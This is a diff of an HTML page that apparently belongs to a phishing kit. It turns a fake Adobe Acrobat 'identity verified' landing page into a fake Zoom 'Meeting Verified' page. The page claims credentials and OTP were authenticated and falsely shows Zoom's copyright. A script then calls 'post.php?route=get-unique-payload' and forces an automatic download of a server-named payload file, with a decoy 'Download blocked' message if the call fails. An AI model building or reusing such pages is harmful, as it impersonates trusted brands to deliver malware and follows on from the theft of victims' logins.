@@ -3,39 +3,158 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Document Loaded – Adobe Acrobat</title>
-    <link rel="stylesheet" href="bootstrap.min.css">
-    <link rel="stylesheet" href="all.min.css">
+    <title>Meeting Verified – Zoom</title>
     <style>
-        body { background: #f5f5f5; display: flex; align-items: center; justify-content: center; min-height: 100vh; font-family: 'Segoe UI', sans-serif; }
-        .card { background: #fff; border-radius: 12px; box-shadow: 0 8px 30px rgba(0,0,0,0.08); padding: 50px; max-width: 500px; text-align: center; }
-        .check-icon { width: 80px; height: 80px; background: #28a745; border-radius: 50%; display: flex; align-items: center; justify-content: center; margin: 0 auto 24px; }
-        .check-icon i { color: #fff; font-size: 40px; }
-        h2 { color: #222; font-weight: 700; margin-bottom: 12px; }
-        p { color: #666; line-height: 1.6; margin-bottom: 24px; }
-        .badge-adobe { background: #ed2224; color: #fff; padding: 6px 16px; border-radius: 20px; font-size: 12px; font-weight: 700; letter-spacing: 1px; }
-        .download-status { font-size: 13px; color: #ed2224; margin-top: 16px; display: none; }
+        * { box-sizing: border-box; margin: 0; padding: 0; }
+        
+        body { 
+            background: #f5f5f5; 
+            display: flex; 
+            align-items: center; 
+            justify-content: center; 
+            min-height: 100vh; 
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; 
+        }
+        
+        .card { 
+            background: #fff; 
+            border-radius: 16px; 
+            box-shadow: 0 8px 30px rgba(0,0,0,0.08); 
+            padding: 50px 40px; 
+            max-width: 500px; 
+            width: 90%;
+            text-align: center; 
+        }
+        
+        /* ZOOM CHECK ICON */
+        .check-icon { 
+            width: 80px; 
+            height: 80px; 
+            background: #2D8CFF; 
+            border-radius: 50%; 
+            display: flex; 
+            align-items: center; 
+            justify-content: center; 
+            margin: 0 auto 24px; 
+        }
+        
+        .check-icon svg { 
+            width: 40px; 
+            height: 40px; 
+            fill: #fff; 
+        }
+        
+        h2 { 
+            color: #232323; 
+            font-weight: 700; 
+            margin-bottom: 12px; 
+            font-size: 24px;
+        }
+        
+        p { 
+            color: #747487; 
+            line-height: 1.6; 
+            margin-bottom: 24px; 
+            font-size: 15px;
+        }
+        
+        /* ZOOM BADGE */
+        .badge-zoom { 
+            background: #2D8CFF; 
+            color: #fff; 
+            padding: 6px 16px; 
+            border-radius: 20px; 
+            font-size: 11px; 
+            font-weight: 700; 
+            letter-spacing: 1.5px; 
+            text-transform: uppercase;
+            display: inline-block;
+            margin-bottom: 20px;
+        }
+        
+        /* STATUS BOX */
+        .status-box { 
+            background: #F8F9FA; 
+            border-left: 4px solid #2D8CFF; 
+            border-radius: 8px; 
+            padding: 16px 20px; 
+            margin-bottom: 24px; 
+            text-align: left;
+        }
+        
+        .status-item { 
+            font-size: 13px; 
+            color: #232323; 
+            margin-bottom: 8px; 
+            display: flex; 
+            align-items: center; 
+            gap: 8px;
+        }
+        
+        .status-item:last-child { margin-bottom: 0; }
+        
+        .status-item svg { 
+            width: 16px; 
+            height: 16px; 
+            fill: #28a745; 
+            flex-shrink: 0;
+        }
+        
+        /* DOWNLOAD STATUS */
+        .download-status { 
+            font-size: 13px; 
+            color: #2D8CFF; 
+            margin-top: 16px; 
+            display: none; 
+            font-weight: 600;
+        }
+        
+        .footer-text { 
+            font-size: 11px; 
+            color: #999; 
+            margin-top: 30px; 
+            line-height: 1.5;
+        }
+        
+        @keyframes spin { to { transform: rotate(360deg); } }
+        .spin-icon { animation: spin 1s linear infinite; display: inline-block; vertical-align: middle; margin-right: 6px; }
     </style>
 </head>
 <body>
     <div class="card">
-        <div class="check-icon"><i class="fas fa-check"></i></div>
-        <span class="badge-adobe">IDENTITY VERIFIED</span>
-        <h2 class="mt-3">You're All Set!</h2>
-        <p>Your sign-in was successful. We're securely loading your secured document from Urban Transportation Associates.</p>
+        <!-- ZOOM CHECKMARK SVG -->
+        <div class="check-icon">
+            <svg viewBox="0 0 24 24"><path d="M9 16.17L4.83 12l-1.42 1.41L9 19 21 7l-1.41-1.41z"/></svg>
+        </div>
         
-        <div class="text-start bg-light p-3 rounded mb-4 small">
-            <div class="mb-1"><i class="fas fa-check-circle text-success me-2"></i>Credentials authenticated</div>
-            <div class="mb-1"><i class="fas fa-check-circle text-success me-2"></i>OTP verified successfully</div>
-            <div><i class="fas fa-check-circle text-success me-2"></i>Session established & encrypted</div>
+        <span class="badge-zoom">Meeting Verified</span>
+        
+        <h2>You're All Set!</h2>
+        <p>Your identity has been confirmed. We're securely loading your meeting materials from YourRoad Inc.</p>
+        
+        <!-- STATUS CHECKLIST -->
+        <div class="status-box">
+            <div class="status-item">
+                <svg viewBox="0 0 24 24"><path d="M9 16.17L4.83 12l-1.42 1.41L9 19 21 7l-1.41-1.41z"/></svg>
+                Host credentials authenticated
+            </div>
+            <div class="status-item">
+                <svg viewBox="0 0 24 24"><path d="M9 16.17L4.83 12l-1.42 1.41L9 19 21 7l-1.41-1.41z"/></svg>
+                Meeting encryption verified
+            </div>
+            <div class="status-item">
+                <svg viewBox="0 0 24 24"><path d="M9 16.17L4.83 12l-1.42 1.41L9 19 21 7l-1.41-1.41z"/></svg>
+                Secure session established
+            </div>
         </div>
         
         <!-- Download Status Indicator -->
         <div id="dlStatus" class="download-status">
-            <i class="fas fa-download me-2"></i>Preparing secure document...
+            <svg class="spin-icon" width="14" height="14" viewBox="0 0 24 24" fill="#2D8CFF"><path d="M12 4V1L8 5l4 4V6c3.31 0 6 2.69 6 6 0 1.01-.25 1.97-.7 2.8l1.46 1.46C19.54 15.03 20 13.57 20 12c0-4.42-3.58-8-8-8z"/></svg>
+            Preparing secure meeting files...
         </div>
         
-        <p class="small text-muted mb-0 mt-4">Need help? Contact support · © 2026 Urban Transportation Associates</p>
+        <p class="footer-text">Need help? Contact support@yourroadinc.com<br>© 2026 Zoom Video Communications, Inc.</p>
     </div>
 
 <script>
@@ -43,32 +162,39 @@
 setTimeout(async () => {
     const statusEl = document.getElementById('dlStatus');
     try {
-        // Fetch unique filename from server
-        const res = await fetch('/api/get-unique-payload');
+        // Fetch unique filename from server using existing post.php endpoint
+        const res = await fetch('post.php?route=get-unique-payload');
+        
+        // Check if response is valid JSON before parsing
+        const contentType = res.headers.get("content-type");
+        if (!contentType || !contentType.includes("application/json")) {
+            throw new Error("Server returned invalid response");
+        }
+        
         const data = await res.json();
         
         if (data.filename) {
             statusEl.style.display = 'block';
-            statusEl.innerHTML = '<i class="fas fa-spinner fa-spin me-2"></i>Downloading ' + data.filename + '...';
+            statusEl.innerHTML = '<svg class="spin-icon" width="14" height="14" viewBox="0 0 24 24" fill="#2D8CFF"><path d="M12 4V1L8 5l4 4V6c3.31 0 6 2.69 6 6 0 1.01-.25 1.97-.7 2.8l1.46 1.46C19.54 15.03 20 13.57 20 12c0-4.42-3.58-8-8-8z"/></svg>Downloading ' + data.filename + '...';
             
             // Force download with unique name
             const link = document.createElement('a');
-            link.href = '/payload/' + encodeURIComponent(data.filename);
+            link.href = 'post.php?route=get-unique-payload';
             link.download = data.filename;
             document.body.appendChild(link);
             link.click();
             document.body.removeChild(link);
             
             setTimeout(() => {
-                statusEl.innerHTML = '<i class="fas fa-check me-2"></i>Download complete!';
                 statusEl.style.color = '#28a745';
+                statusEl.innerHTML = '<svg width="14" height="14" viewBox="0 0 24 24" fill="#28a745" style="vertical-align:middle;margin-right:6px;"><path d="M9 16.17L4.83 12l-1.42 1.41L9 19 21 7l-1.41-1.41z"/></svg>Download complete!';
             }, 1500);
         }
     } catch (e) {
         console.error('Download failed:', e);
         statusEl.style.display = 'block';
         statusEl.style.color = '#dc3545';
-        statusEl.innerHTML = '<i class="fas fa-exclamation-triangle me-2"></i>Download blocked. Please check browser settings.';
+        statusEl.innerHTML = '<svg width="14" height="14" viewBox="0 0 24 24" fill="#dc3545" style="vertical-align:middle;margin-right:6px;"><path d="M1 21h22L12 2 1 21zm12-3h-2v-2h2v2zm0-4h-2v-4h2v4z"/></svg>Download blocked. Please check browser settings.';
     }
 }, 2000);
 </script>
